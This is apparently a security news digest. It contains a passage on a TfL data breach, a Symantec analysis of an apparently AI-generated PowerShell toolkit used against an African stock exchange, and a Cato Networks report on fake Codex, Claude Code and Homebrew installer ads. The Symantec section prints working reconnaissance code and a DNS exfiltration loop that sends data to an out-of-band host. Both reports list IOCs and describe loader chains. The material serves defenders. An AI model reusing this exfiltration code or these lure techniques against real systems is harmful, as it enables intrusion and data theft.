-Customers whose account details were potentially compromised include children with Zip Oyster cards, whose ages range from 5-18. However, Verma said he does not believe the names or date of births of any children with a Zip Oyster card have been compromised.
-
-Other customer accounts that may have been affected are those who have 18+ Student Oyster cards, 18-25 Care Leaver Oyster photocards, 60+ London Oyster photocards, Apprentice Oyster photocards and Veterans Oyster photocard.
-
-TfL’s current assessment is that no passwords, bank or payment card details or customer journey information were accessed in the breach.
-
-Verma added that TfL, which manages most of London’s public transport network, has now contained the incident.
-
-“Due to the speed with which this incident was identified and addressed, we believe that the number of customers who could have been affected was significantly reduced,” he said.
-
-“We are continuing to investigate what has happened but have already contacted affected customers to make them aware of this,” Verma continued.
-
-The body has informed the UK’s data protection regulator, the Information Commissioner’s Office (ICO), of the incident.
-
-TfL Customers Urged to Change Passwords
-
-While there is currently no evidence that the affected data has been misused, TfL said it will be asking all photocard customers to change their password, security question and answer. It also advises customers to change their password on any other online service using the same information.
-
-Commenting on the incident, Jamie Akhtar, CEO and co-founder at CyberSmart, warned that cybercriminals could use the compromised details to launch convincing phishing emails or text messages impersonating TfL.
-
-“Account holders should be particularly cautious of unexpected communications, avoid clicking suspicious links and always verify messages through TfL's official website or customer service channels,” Akhtar said.
-
-The TfL photocard website remains offline at the time of writing and displays the following message: “We are currently investigating an issue where photocard customers have received emails asking them to create an account, when they already have a Photocard account. We have temporarily taken the TfL Photocard portal down while this is being investigated and apologise for any inconvenience this may cause.”
-
-Current Oyster photocard customers can continue to travel as normal, while any customer who need to renew their photocard or query any journey history can still do so by contacting TfL’s Customer Services.
-
-Verma said TfL hopes to restore the affected website services “as quickly as possible.”
-
-TfL was previously impacted by a cyber-attack in September 2024, resulting in customer data being breached. This included Oyster refund data, encompassing bank account numbers and sort codes for around 5000 customers.
-
-Two individuals, Owen Flowers, 18, and Thalha Jubair, 20, were each sentenced to five years and six months in prison after being convicted of offenses relating to the attack in July 2026, which the judge said was motivated in part by “selfish bravado” rather than purely financial gain.
-
-Image credit: David G40 / Shutterstock.com
-
-### [Major African Stock Exchange Targeted in AI-Assisted Attack](https://www.security.com/threat-intelligence/african-stock-exchange-ai-assisted-attack)
-2026-11-19 · Broadcom/Symantec Blog · Broadcom / Symantec
-Evidence: first-party · single source · full text
-
-> In those attacks the group exploited the ProxyShell and ProxyLogon vulnerabilities in public-facing Microsoft Exchange servers to install web shells, and it used a backdoor that...
-
-What the commands revealed
-
-The commands used to run the modules give us an indication of what the attackers targeting this organization were interested in. In the modules’ commands, data is exfiltrated to a DNS server, and there's a sub-domain that changes according to what the command does – such as ‘spid1’ for Host and Process Enumeration and ‘awslocal1’ for Cloud and Devops Hunting, and so on. The functionalities of the modules included:
-
-Host and Process Enumeration (spid1, proc2, proc3, smbctx1, smbsc1): Collects the machine name, current user identity, mapped network drives, SMB connections, and running process trees (including parent processes and full command-line arguments via WMI).
-
-Cloud and DevOps Hunting (awslocal1): Searches for AWS CLI configurations, environment variables related to databases or secrets, and active processes for tools like Docker, Kubernetes, Terraform, Jenkins, and GitLab.
-
-Web Server (IIS) Profiling (iis1, iisa1, iisp2): Interrogates IIS using the WebAdministration module to map out local websites, application pools, physical disk paths, bindings, and pool identity users.
-
-Secret and Credential Scraping (cfg1, sites1, xpjs1, dep1, sysm1, sysh1, sysv2, gpp1, awsa1): Recursively scans local web roots, deployment directories (C:\Deployer), and the domain's SYSVOL network share. It specifically targets configuration files (.xml, .json, .env, web.config) looking for hardcoded passwords, Group Policy cpassword fields, AWS access keys, and database connection strings.
-
-Database Probing (rdsnet1, scq1): Attempts direct TCP connections to an AWS RDS PostgreSQL instance on port 5432 and uses integrated Windows authentication to query a Microsoft SQL Server for system user and version data.
-
-SharePoint and Source Code Enumeration (spf1, spl1, spd1, spd2, sps1, tfs1, tfs2): Loads the SharePoint PowerShell snap-in to iterate through all sites and document libraries, searching for files containing sensitive keywords like “aws”, “credential”, or “password”. It also queries Team Foundation Server (TFS) APIs for project lists.
-
-API Exploitation and Lateral Movement (api1, api2, map1, dbg1, adm1, admt1, adm2, keys1, key4, xtok1, cscs1, ipo1): Probes an internal API for debugging endpoints. It then attempts to authenticate to an admin endpoint using hardcoded credentials to extract JWT tokens. Finally, it uses extracted tokens and API keys to query authenticated endpoints for user profiles and banking data.
-
-SCCM Reconnaissance and Lateral-movement Targeting (cas1, wmi1, scq1, smbsc1): Queries the SCCM AdminService and WMI (SMS_R_System) to find which machine a given user, likely admin, last logged on to, and enumerates the SCCM server's shares.
-
-Harvested-credential Validation (keys1, key4, xtok1): Cycles through several harvested x-api-key values and a bearer token against the same endpoints to see which one works.
-
-Capital-markets Data Access (cscs1, ipo1): Queries critical endpoints for investor and market data
-
-Signs of AI authorship
-
-The case for AI authorship rests on how uniform the modules are. Each one opened with the same error-handling line, used the same outer try/catch, hex-encoded its output the same way and returned the same empty-output sentinel. The DNS exfiltration loop was copied byte for byte into all 41 modules. A programmer building a toolkit would normally write that function once, while a model asked for a standalone script each time has no reason to.
-
-Variable names were generic, and error handling was uniformly verbose. One module contained a progress variable that no other module had, as if a model had improved a single script in isolation during iterative prompting. Another submitted an invalid credential as a deliberate test. The pace was also consistent with automated tooling, with a new module starting every few seconds. The level of detail included in the commands is another tell-tale sign that AI was used:
-
-$ErrorActionPreference = 'SilentlyContinue' try { $a = [string]((& { $j=Start-Job -ScriptBlock {try{Get-WmiObject -ComputerName '<redacted>-SCCM.<redacted>.com' -Namespace 'root\sms\site_<redacted>' -Class SMS_R_System -Filter "LastLogonUserName='<redacted>'" -Property Name,LastLogonUserName,ResourceId -ErrorAction Stop|ForEach-Object{'NAME='+$_.Name+';USER='+$_.LastLogonUserName+';RID='+$_.ResourceId}}catch{'WMIERR='+$_.Exception.GetBaseException().Message}} if(Wait-Job $j -Timeout 18){Receive-Job $j}else{Stop-Job $j;'WMIERR=TIMEOUT'};Remove-Job $j -Force } | Out-String).Trim()) } catch { $a = 'ERR:' + $_.Exception.Message } $b = -join ([Text.Encoding]::UTF8.GetBytes($a) | ForEach-Object { $_.ToString('x2') }) if ($b.Length -eq 0) { $b = '454d505459' } for ($i = 0; $i -lt $b.Length; $i += 50) { $n = [Math]::Min(50, $b.Length - $i) $v = $b.Substring($i, $n) try { [Net.Dns]::GetHostAddresses("$i.$v.wmi1.danoam334iqjo0ap2scg6ofosjxfgqhsa.oast.pro") | Out-Null } catch {} }
-
-None of these signals is conclusive on its own, but taken together they fit AI-assisted or AI-generated authorship better than they fit bespoke attacker tooling. We could not identify which model may have been used.
-
-DNS exfiltration through a testing service
-
-Each module hex-encoded its output, split it into 50 hex character chunks and resolved a DNS name for each chunk. The names were unique subdomains of a single token under oast[.]pro, a public out-of-band testing service. The output would have left the server as DNS lookups rather than as web requests, and it would have been collected by whoever controlled the token. This is the exfiltration loop as it appeared in the modules:
-
-$b = -join ([Text.Encoding]::UTF8.GetBytes($a) | ForEach-Object { $_.ToString('x2') }) if ($b.Length -eq 0) { $b = '454d505459' } for ($i = 0; $i -lt $b.Length; $i += 50) { $n = [Math]::Min(50, $b.Length - $i) $v = $b.Substring($i, $n) try { [Net.Dns]::GetHostAddresses("$i.$v.<module>.<token>.oast[.]pro") | Out-Null } catch {} }
-
-This is an unusual technique and may have been an additional attempt by the actors involved in this activity to stay under the radar and avoid detection.
-
-Witchetty and the attribution question
-
-Witchetty was first documented by ESET in April 2022 as one of three sub-groups of TA410, a cyberespionage operation with some links to the Cicada (aka APT10) group. In September 2022, we reported on Witchetty attacks carried out between February and September of that year against two governments in the Middle East and this same African stock exchange. In those attacks the group exploited the ProxyShell and ProxyLogon vulnerabilities in public-facing Microsoft Exchange servers to install web shells, and it used a backdoor that hid its payload in an image.
-
-Six persistence implants were present on the server in April 2026, and one of the Witchetty implants was first seen in 2020. The toolkit was different. It was modular and focused on cloud secrets and financial APIs, and it ran from a web shell under the IIS worker process, which suggests that a vulnerability may have been exploited to gain access. Web shells on public-facing servers featured in the 2022 Witchetty attacks, but the focus on cloud secrets and financial APIs differs from the Witchetty activity we have seen in earlier cases. For that reason, we treat the implants and the toolkit separately.
-
-Three explanations fit the evidence. Witchetty may have returned with new tooling. A second and more capable operator may have used the access that Witchetty established. Or an unrelated actor may have used the same compromise. We could not rule out any of them.
-
-Significance
-
-The toolkit is notable for how it was produced as much as for what it did. If the modules were generated by a model, an operator could produce 41 purpose-built scripts for one target without writing the shared plumbing by hand, and run them in a little over three minutes. The uniformity that points to AI authorship also gives defenders something to look for, since the same scaffold and exfiltration loop appeared in every module.
-
-The targets of the credential tests were the exchange's own investment API and a securities depository gateway. We found no evidence of privilege escalation or data theft, and the results of the modules went to a collector that we cannot see. Whether any credentials or keys worked, and what the attackers intended to do with them, remains unknown. However, the targeting of a financial institution like a stock exchange is in itself significant and does seem to follow with the ongoing trend of attackers focusing on financial organizations, while now also using AI to carry out these attacks.
-
-Protection
-
-For the latest protection updates, please visit the Symantec Protection Bulletin.
-
-If an IOC is malicious and the file is available to us, Symantec Endpoint products will detect and block that file.
-
-Indicators of Compromise
-
-File indicators
-
-8940de2ada979ad2c53ece0b5cb84100c4df0a024b4b363e96cb6a67469e30d5 - Mimikatz
-
-5c4f6e21877dfd71e3e95254c6193457e9aab10aca7459ddaeb6d711997190de - Loader
-
-982750f4f9edd2ef51b9972a1018a8777bd9d65e0d2e43977a522bdc73ddef5f – Persistence implant that hijacks the Avast wsc_proxy component
-
-1363534d205ad60f6700d81f2af2c0ce6d959b73fd405adbb598072395bd26e5 – Persistence implant (ShellcodeLoader)
-
-0ad7e39ce6b9b7637a002c352637089f6ccf8ae39206a7d895266b21ca26ff0f – RC4-encrypted loader
-
-2e223e3c6dc7a130f0281a6c608cd58c153ec026c020c8a661b60a1e285140bf – Utility that base64-encodes beacon.bin, XORs it with 0x53 and writes Default.xml
-
-5a2f093f7ae25c5e381647549496acf375e18dd95263b921518e340ee78e5377 – DLL loader that runs only inside svchost, decrypts WindowsUpdate.xml with XOR 0x53 and maps the payload in memory
-
-b1155f47910f032217352c3a302c01de4d15cabda34331d2866f5d7a52b3ecde – Similar loader, host process svchost.exe
-
-b737eae170534f5965b90f4af807cb3f728498f3bccc9355a0afc0171e413230 – Similar loader, host process svchost.exe
-
-5fd9a352d1bec4a11134ee140aa278d07d720b45493a7f01a548293f412972ce – Similar loader, host process svchost.exe
-
-242c411cd415d55e67aae75759e5c07720fcdddc0378b5e35d4c1e4ab2b01eb8 – Similar loader, host process svchost.exe
-
-af3737ba032b8c5d3403064899ab6cc48610a397d9f67b626f99b2f0f5082202 – Similar loader, host process VSPerfCmd.exe
-
-6b3061d6e042744bb484b725031e7916b31ad224318a8c0441b9ead14ab853d5 – DLL loader that decrypts setting.dat with a repeating 16-byte XOR key and maps it in memory
-
-9b4dadaa55479727f7c0034ff9c07165597b9a9a9376b6e564634eeaf1c6b876 – DLL loader that decrypts setting.dat with a repeating 16-byte XOR key and maps it in memory
-
-d732660db5af253aacbc580d6114d59d233c48b3a5ead6dcfcb55246252abed2 – DLL loader that decrypts setting.dat with a repeating 16-byte XOR key and maps it in memory
-
-85e75e78a545d2fe11ac19385cc8c0789e1056a2cd4edfec32a6a6b113001e5a – Loader that decodes mfeann.log and injects it as x64 shellcode
-
-1c1704d789332c4d6ce57139d27194ac64c27bfbb1368f1006ffc3c96f3bcb80 – Nim-compiled DLL impersonating VSPMsg.dll, loader for Msg.log
-
-3ca9d65046420592e726776bb26b08719721d108f6947fd22af1d5e7cac33edc – Cobalt Strike beacon
-
-30dc80cb4c791d80eb21597232fb2f5a4111bf3dfad32c736b789d77127310ef – Cobalt Strike beacon
-
-152c125eacdacc69406b120afd95994eef0f7a0cd638c2d8723e64f79344a336 – Cobalt Strike beacon
-
-8129e103509f00f40a6a2740b76bc3f9449ac09cd9222ba289e52e86f31f616e – Cobalt Strike beacon
-
-26dc22c99e5e88363818e56dc5883258f048e426c9aa515887bf5d06872782f9 – Not available for analysis
-
-53ddb6c51aca4bd6b00ed83a8019ee1440351f8eeb95a7b6c74a2b75210d85b2 – Not available for analysis
-
-af295b5081ccdfd601a0aaecaa81fe1aa92125b548063863dbca2011cef658ce – Not available for analysis0f2c40d31887418de304ca182afb4f4fecfe95937068f11fc798778c2ca95e3f – mfeann.exe
-
-002ce0d28ec990aadbbc89df457189de37d8adaadc9c084b78eb7be9a9820c81 – vsperfcmd.exe
-
-Network IOCs
-
-danoam334iqjo0ap2scg6ofosjxfgqhsa[.]oast[.]pro
-
-### [Threat Actors Abuse Suspected Compromised Google Ads Accounts to Target Developers with Fake Tools](https://www.catonetworks.com/blog/threat-actors-abuse-suspected-compromised-google-ads-accounts-to-target-developers-with-fake-tools/)
-2026-11-19 · Cato Networks Blog · Cato Networks
-Evidence: first-party · single source · full text
-
-> Malwarebytes documented how attackers phish advertiser accounts and then use them to run malicious ads
-
-Executive summary
-
-We investigated malicious Google ads promoting fake Codex, Claude Code, and Homebrew installers. The ads appeared under identities associated with apparently legitimate businesses unrelated to the advertised tools, suggesting compromised Google Ads accounts or misuse of advertiser identities. By combining familiar software brands with routine installation steps, the lures targeted developers and technically experienced users with instructions to run unsafe commands.
-
-Building on our earlier Codex ClickFix analysis, we mapped shared infrastructure behind multiple Claude and Codex lures. Domain reuse and similar delivery scripts connect part of this activity to an Atomic macOS Stealer (AMOS)-associated delivery system. Additional analysis of a malicious macOS application delivered through Homebrew lookalikes reveals another delivery method, but does not establish a single operator or malware family across all cases. We continuously update Cato’s global blocklist with malicious infrastructure identified through our research.
-
-Figure 1. Illustrated command-based route from a sponsored search result through a fake developer-tool installer to payload delivery.
-
-Technical analysis
-
-Advertiser abuse and redirects
-
-Developer tool ads under unrelated business identities
-
-A mismatch in the ads stood out. Ads for developer tools appeared under identities associated with real businesses whose products and services were unrelated to the advertised tools. We corroborated their business presence through company websites and independent reviews. In one example, a health and nutrition advertiser’s profile displayed product promotions alongside a malicious Codex ad. The Codex ad still contained fragments of health-product language. Figure 2 shows this example with the advertiser’s name redacted.
-
-This mismatch supports our assessment of suspected account or advertiser-identity abuse. The redacted material also includes an Ahdoot & Wolfson notice investigating a potential data breach affecting the company. That notice does not establish that the Google Ads account was compromised or connect the potential breach to the malicious ad. Google’s advertiser identity verification does not confirm account compromise either.
-
-Figure 2. Captured Codex ad and Google advertiser disclosure showing a developer-tool promotion under a health-and-nutrition business identity. The lower panel reproduces a separate potential-breach investigation notice. Names are redacted.
-
-The advertiser may also be a victim. Malwarebytes documented how attackers phish advertiser accounts and then use them to run malicious ads. That reporting explains a possible mechanism for the mismatch we observed, without establishing how these particular ads were placed or who operated them.
-
-Selective delivery through redirects
-
-We followed a sponsored result for “claude code mac download” through a Google redirect to parentpreneurx[.]com. The destination presented Claude installation as a single-command task. This is the premise of ClickFix-style social engineering, which persuades a user to carry out the execution step by copying and running a command.
-
-The same redirect chain exposed the installation lure under some access conditions and returned benign content under others. This behavior is consistent with traffic cloaking, where different visitors see different destinations or pages. It can make a malicious ad harder to investigate, although our observations do not isolate which visitor characteristic caused the difference.
-
-The Homebrew investigation recorded similar Google /url redirects to homebrexwin[.]com and storageprofiler[.]com. The captured Claude request and one Homebrew request included source=gmail. A second Homebrew request omitted the source parameter. The Claude request used the q parameter for the destination and also included Google Ads tracking parameters. The source=gmail label does not establish that the visitor came from Gmail or that a Gmail account or Google’s redirect service was compromised. These redirect similarities prompted further investigation, while reuse of the same downstream domains provided stronger evidence of a connection between the Claude and Codex lures.
-
-Shared infrastructure links Claude and Codex lures
-
-Our main finding is that several sites impersonating different developer tools referenced the same downstream domains. The infrastructure records link Codex and Claude lures through basequill9[.]com and stride25[.]com. Another pair of Codex sites shares plume-compass[.]com. These are additional connections beyond the grove-satin[.]com link discussed in our earlier report.
-
-Domain reuse across lures
-
-Reuse of the same downstream domains across the investigated lures provides stronger evidence of a connection than shared CDN IP addresses or similar page designs. Figure 3 and the table summarize these overlaps. Some domains are described as C2-related in the investigation records, but their precise traffic roles remain unconfirmed.
-
-Figure 3. Mapping of Codex and Claude lure sites to reused downstream domains, showing the additional cross-brand connections alongside the previously reported telemetry link.
-
-Observed sites
-
-Shared infrastructure
-
-What the connection supports
-
-codex-notes, cli-desktop, claud-tips
-
-basequill9[.]com Recorded as C2-related
-
-Links Codex and Claude lures. The exact traffic role needs validation.
-
-claud-tips and cli-codex
-
-stride25[.]com Recorded as first-stage C2-related
-
-Another connection across Claude and Codex lures.
-
-codex-craft and codex-desk
-
-plume-compass[.]com
-
-Links this pair of Codex sites.
-
-Previously reported Claude and Codex connection
-
-grove-satin[.]com /api/metrics/run?event=pasted Similar staged-loader behavior
-
-Provides the previously reported reference connection.
-
-Several Codex and Claude hosts
-
-Shared Cloudflare addresses, including 188.114.96[.]9 and 188.114.97[.]9
-
-Hosting context only. Shared addresses are weak attribution evidence.
-
-Homebrew redirect cases
-
-Google /url redirects and ad-tracking parameters
-
-A similar distribution method, with no demonstrated shared C2.
-
-claude-tools
-
-kmtxyn[.]com/agent Native-payload download
-
-A separate JXA chain, with no shared domain identified linking it to the Claude and Codex cluster.
-
-nomeibrew and pirloz
-
-Settings API and a separately documented application-based delivery chain
-
-Additional delivery evidence. A connection to the Claude and Codex cluster is unconfirmed.
-
-These overlaps support our assessment that portions of the Claude and Codex activity are related. They could reflect one operator, shared tooling, or a common distribution service. Shared Cloudflare addresses alone cannot resolve that question. Cloudflare can sit between a visitor and a website, so its shared network addresses do not identify the underlying origin server or establish that two sites belong to one campaign.
-
-The Claude loader and its connection to Codex
-
-The Claude case shows how the infrastructure connection works in practice. Its fake installation page asked visitors to run one command, matching a workflow familiar to developers. Behind that instruction, the delivery chain reused grove-satin[.]com, which also appears in the August 17 Codex infrastructure records. Figure 4 reconstructs the lure.
-
-Figure 4. Illustration of the Claude-branded installation lure at parentpreneurx[.]com and the instruction to retrieve remote content for execution in Terminal.
-
-The command first displays an Apple App Store URL. It then decodes a separate URL hidden with Base64 encoding and retrieves a script from vine-96[.]com for execution in zsh. Displaying the Apple URL does not authenticate the separately retrieved script.
-
-The loader disguises its active content as update and cache-maintenance work, reconstructs command names from variables, and derives an AES key from a calculated value. It decrypts an AES-128-CTR container, decompresses it with gunzip, and evaluates the recovered shell code. This resembles the encrypted-loader design observed in the Codex investigation.
-
-The decoded stage sends a background HTTP POST to grove-satin[.]com/api/metrics/run?event=pasted with user and BuildID headers. Without waiting for that request to finish, the script attempts to retrieve the payload from vine-96[.]com, write it to /tmp/helper, remove extended attributes, make it executable, and launch it. Figure 5 separates the telemetry request from payload retrieval.
-
-Figure 5. Claude shell-loader sequence. Background telemetry to grove-satin[.]com runs independently of payload retrieval from vine-96[.]com and the subsequent execution attempt.
-
-Reuse of grove-satin[.]com and similarities in the encrypted loader link this Claude chain to the earlier Codex activity. The POST request is loader-stage telemetry and does not establish the final payload’s C2 or exfiltration destinations.
-
-The loader and telemetry behavior support an AMOS-associated delivery assessment. SANS documented an AMOS infection chain with a Base64-decoded loader URL, an event=pasted telemetry request and a separate update-themed payload URL. These similarities support the delivery assessment without independently identifying the operator or proving that every payload in this report is AMOS.
-
-Additional Codex infrastructure observations
-
-Our earlier Codex report described malicious installer and benign decoy presentations on swiftsaverfin[.]com. The August 14 investigation notes identify the decoy as a fake TALLY application. Figure 6 illustrates those observations. The additional infrastructure finding is a change in the downstream domain associated with the lure.
-
-Figure 6. Illustration of the Codex installer lure and TALLY-themed decoy recorded on the same host, swiftsaverfin[.]com.
-
-The later infrastructure records associate swiftsaverfin[.]com with mossmesh17[.]com, described as a downloader or C2-related domain. NXDOMAIN was recorded for mossmesh17[.]com at the time of that check.
-
-Additional delivery chains
-
-Claude impersonation through JXA
-
-Our infrastructure notes recorded claude-tools[.]com offering a DMG download. Analysis dated September 14 documented a separate ClickFix chain retrieving JavaScript for Automation (JXA) from the same domain. The JXA profiled the host and used the results to derive a key that unlocked an embedded downloader.
-
-That downloader requested a macOS executable from kmtxyn[.]com/agent, built a counterfeit Finder.app in the user’s Application Support directory, and launched it while displaying a false installation error. Figure 7 shows the sequence. The analysis describes later selection of command-and-control servers through disk-image helper components, but does not provide the resulting addresses or confirm the malware family. We therefore classify kmtxyn[.]com as a payload host and do not link this chain to the Claude and Codex cluster on the available evidence.
-
-Figure 7. The JXA loader from claude-tools[.]com derives a decryption key from host characteristics, retrieves a native payload from kmtxyn[.]com/agent and launches it in a Finder-masquerading application.
-
-Homebrew lures and installation settings
-
-The August Homebrew cases follow the same broad search-to-installer pattern, but the records do not include a recovered payload or confirmed C2 for homebrexwin[.]com or storageprofiler[.]com. We therefore keep those cases separate from the linked Claude and Codex activity.
-
-Another lookalike, nomeibrew[.]com, obtained installation settings through /api/track.php?get_settings=1. The response supplied a genuine brew.sh redirect and a custom command that placed a Base64-encoded pirloz[.]com download before the real Homebrew installation command. Mixing an unrelated download with legitimate installer references can make the overall instruction look familiar.
-
-There is an important limit to this evidence. The command uses curl -k, which disables TLS certificate verification for the pirloz request, and runs the genuine Homebrew installer only if that download succeeds. The captured snippet does not explicitly run the downloaded response. It therefore does not establish AMOS installation or a transition to the application-based delivery chain described next.
-
-Figure 8. The nomeibrew[.]com settings API returns genuine Homebrew installer references alongside a Base64-encoded pirloz[.]com download URL.
-
-Malicious macOS application delivered through Homebrew lookalikes
-
-Analysis dated September 11 documented a separate disk-image delivery chain associated with nomeibrew[.]com and pirloz[.]com. The disk image contained a malicious arm64 macOS application named DayNote, which launched a helper script. Here, DayNote identifies the analyzed sample. Our findings do not establish any connection to legitimate applications using the same name. The helper retrieved update instructions from the daynotest GitHub account through jsDelivr. Because the URL referenced the repository’s main branch, its contents could change after the application had been distributed.
-
-The update instructions concealed another URL using Base64 encoding. A later shell stage decrypted content with AES-128-CTR and decompressed it with gzip to recover instructions for retrieving the final macOS payload. These techniques also appear in the Codex and Claude shell-loader chains described above. Figure 9 illustrates this delivery sequence.
-
-This application-based delivery chain extends our findings for nomeibrew[.]com and pirloz[.]com. The shared loader techniques provide another point of comparison, but do not independently establish a common operator or shared infrastructure with the Claude and Codex cluster. The captured settings command does not show how users reached the disk image, and the final payload’s malware family remains unidentified.
-
-Figure 9. Delivery sequence of the malicious macOS application named DayNote, from its native launcher through GitHub-hosted update instructions, jsDelivr retrieval and encrypted shell stages to the tracked native payload.
-
-How these findings relate to earlier research
-
-Other ClickFix reports show similar methods without a confirmed infrastructure link
-
-The Huntress Custom GPT investigation describes Google Ads directing users to attacker-created Custom GPTs, followed by a Google Sites ClickFix page and a Windows installer delivering remote-access malware. It shares the abuse of paid search and familiar platforms with our findings. The operating system, delivery sequence, and payload differ, and its listed delivery addresses do not appear in our infrastructure summary.
-
-The CERT-UA UAC-0277 report, dated September 30, 2026, describes compromised websites presenting fake Cloudflare verification pages and using ClickFix instructions to deliver MSI packages associated with LUNEXSTEALER.
-
-These reports provide context for similar social engineering. We have not established a shared operator or infrastructure connection between those cases and the activity described here. Impersonating Cloudflare verification is distinct from using Cloudflare’s services to deliver web traffic.
-
-Homebrew impersonation predates this investigation
-
-SecurityWeek reported in January 2025 that Google ads led users to brewe[.]sh and an AMOS installation command. Field Effect separately described hombrewe[.]sh distributing AmosStealer.
-
-In October 2025, Hunt.io mapped at least 85 phishing domains associated with AMOS and Odyssey delivery. Iru documented fake Homebrew pages whose Copy buttons placed a hidden command on the clipboard.
-
-SANS ISC traced a malicious Homebrew ad to a Google Sites lure and MacSync infection in May 2026. Moonlock described rotating Homebrew ads, possible advertiser-account takeovers, and a separate Claude impersonation campaign distributing MacSync. Together, these reports show repeated abuse of the same brands across different malware families. They do not establish one actor behind all the activity.
-
-The legitimate Homebrew project has its own security and supply-chain protections. Fake installer pages try to influence the user’s choice of download source before those safeguards can help establish trust. Our findings do not demonstrate a compromise of Homebrew itself.
-
-Cato protection
-
-We continuously update Cato’s global blocklist with malicious infrastructure identified through our research. These updates support protection as operators change landing pages, telemetry destinations, and payload hosts.
-
-Security teams can connect suspicious browser activity with a newly launched Terminal or shell, followed by unexpected downloads or execution. In these cases, useful leads include /tmp/helper, a Finder.app in a user-writable directory containing C8CB130D, the analyzed application’s helper scripts, and requests to the specific daynotest repository paths through jsDelivr. The IOC section provides the exact values. These contextual leads should be assessed together, rather than used to block legitimate shared services wholesale. Advertisers should review unexpected campaigns and changes to account access when suspicious ads appear under their identities.
-
-Disclosure timeline
-
-These notifications concern suspected misuse of legitimate services by third parties and do not establish a compromise of the providers’ systems or accounts. The timeline summarizes reports, provider responses and subsequent resource-status updates. Dates identify the recorded notification, response or status update.
-
-Event date
-
-Provider
-
-Recorded notification or update
-
-November 6, 2026
-
-Cloudflare
-
-Cloudflare acknowledged our report concerning codex-notes[.]com and stated that it had forwarded the report to the website owner and relevant hosting provider. Cloudflare also stated that it had restricted access to the reported URL(s).
-
-November 6, 2026
-
-Akamai Cloud / Linode
-
-An automated acknowledgment directed abuse reports to the Akamai/Linode reporting portal.
-
-November 6, 2026
-
-M247
-
-We reported nomeibrew[.]com and its historical association with 193.187.151[.]195 to M247 for review.
-
-November 11, 2026
-
-Akamai Cloud / Linode
-
-We submitted the report through the Akamai/Linode abuse portal and received an acknowledgment of receipt.
-
-November 11, 2026
-
-GitHub
-
-The referenced repository was recorded as unavailable.
-
-November 11, 2026
-
-jsDelivr
-
-The referenced update resource served through jsDelivr was recorded as unavailable.
-
-Conclusion
-
-The infrastructure map is the central finding of this follow-up. Domain reuse and similar loaders connect portions of the Claude and Codex activity beyond the individual lures covered in our earlier report. The additional JXA and application-based delivery chains show other routes to macOS payload delivery, while their operators and final malware families remain unconfirmed.
-
-For defenders, the practical value comes from following the full path from the ad and installation instruction to the servers and files involved. A familiar advertiser identity or software brand does not authenticate the command a user is asked to run. Security teams can use the shared domains and delivery patterns documented here to investigate connections between suspicious ads, installer commands and downloaded files.
-
-Indicators of compromise
-
-The indicators reflect historical observations documented in the underlying investigations. The report was initially prepared on October 8, 2026, with additional analysis incorporated on October 20. Disclosure updates and minor editorial revisions continued through November 12, 2026. Infrastructure availability was not revalidated for every indicator. Domains, IP addresses and URLs may have changed or been deactivated since observation. Inclusion does not imply that an indicator remains active or malicious at publication.
-
-Previously reported Claude and Codex indicators are retained for correlation. C2-related labels reflect the investigation records and do not confirm post-execution C2 for every listed domain. Historical IP associations appear separately in the appendix and are not presented as campaign-specific blocking indicators.
-
-Lure delivery and telemetry domains
-
-Indicator
-
-Role or association
-
-parentpreneurx[.]com
-
-Claude installation lure
-
-vine-96[.]com
-
-Claude loader and payload delivery
-
-grove-satin[.]com
-
-Execution telemetry shared by Claude and Codex
-
-homebrexwin[.]com
-
-Homebrew redirect destination, payload not established
-
-storageprofiler[.]com
-
-Homebrew redirect destination, payload not established
-
-codex-notes[.]com
-
-Codex lure associated with basequill9
-
-cli-desktop[.]com
-
-Claude lure associated with sic180 and basequill9
-
-claud-tips[.]com
-
-Claude lure associated with stride25 and basequill9
-
-cli-codex[.]com
-
-Codex lure associated with stride25
-
-codex-craft[.]com, codex-desk[.]com
-
-Codex lures associated with plume-compass
-
-claude-tools[.]com
-
-Claude-branded distribution domain, DMG observation and documented JXA delivery
-
-basequill9[.]com, sic180[.]com, stride25[.]com, plume-compass[.]com
-
-Domains recorded as C2-related in the infrastructure summary
-
-swiftsaverfin[.]com
-
-Codex iframe/lure host
-
-mossmesh17[.]com
-
-Later downloader/C2-related host, NXDOMAIN recorded in notes
-
-bright-links[.]com
-
-Reused Codex iframe host
-
-aspencore18[.]com, atlas-compass[.]com
-
-August 14 Codex payload delivery and telemetry respectively
-
-quill-flint[.]com
-
-August 17 Codex script and payload delivery
-
-nomeibrew[.]com, pirloz[.]com
-
-Homebrew lookalike and download infrastructure associated with the malicious application delivery chain
-
-kmtxyn[.]com
-
-JXA-chain native-payload host, /agent path. Later C2 destinations were not documented
-
-Repository and resource paths
-
-Indicator
-
-Role or association
-
-daynotest/daynoteupdta
-
-GitHub account/repository path used for the application update instructions
-
-daynotest/daynoteupdt
-
-Related update-note repository activity under the same GitHub account
-
-Recorded URLs
-
-Role
-
-Recorded URL
-
-Claude loader
-
-hxxps://vine-96[.]com/curl/iojaglaf/t1f6kticgr6nt9nplkh[.]dat
-
-Claude and Codex telemetry
-
-hxxps://grove-satin[.]com/api/metrics/run?event=pasted
-
-Claude payload
-
-hxxps://vine-96[.]com/N_8qoQC3gmx9CFmwN9nMJ4QoUZtKZ1ua1ThNulPR4kU/Vert/update
-
-Separate Homebrew settings API
-
-hxxps://nomeibrew[.]com/api/track.php?get_settings=1
-
-Separate Homebrew download URL decoded from the settings
-
-hxxps://pirloz[.]com/FRpC3gIThWre.js
-
-JXA native-payload retrieval
-
-hxxps://kmtxyn[.]com/agent
-
-Application update instructions
-
-hxxps://cdn.jsdelivr[.]net/gh/daynotest/daynoteupdta@main/autoupd.note
-
-GitHub and jsDelivr are legitimate shared services. Investigation should focus on the listed account, repository and resource paths. Their inclusion does not imply compromise of either platform.
-
-Previously reported Claude payload hashes
-
-Sample
-
-SHA-256
-
-sample.bin
-
-fcb74c3c5134a97b5bc90b2e0bad67a8e3044f769f844313e21069c7480d97cd
-
-ARM64 sample
-
-48db5d715c583b4495ee1e3095f097ed9bc04625e4516e1fa437fcb374fec249
-
-x86_64 sample
-
-1f252b86edddda142a69cf9059b67a4aa842f7fd8aedbfdd6937850138e3a63e
-
-The earlier Codex article contains the corresponding Codex payload hashes and full historical delivery URLs.
-
-Additional macOS sample hashes
-
-Sample
-
-SHA-256
-
-JXA loader
-
-780877f5f10a45a21c919ff3ebf8624ac69561afb287acdce3013648983b5bb7
-
-JXA-chain parent C8CB130D
-
-36d7659398de3c7e22652835316db5b20549e010c1460038c3bf368a7d00767c
-
-JXA-chain ARM64 artifact or slice
-
-d3dfa772a1f13445016981cdd8b340ede45f35edc3964079dc025974f745befb
-
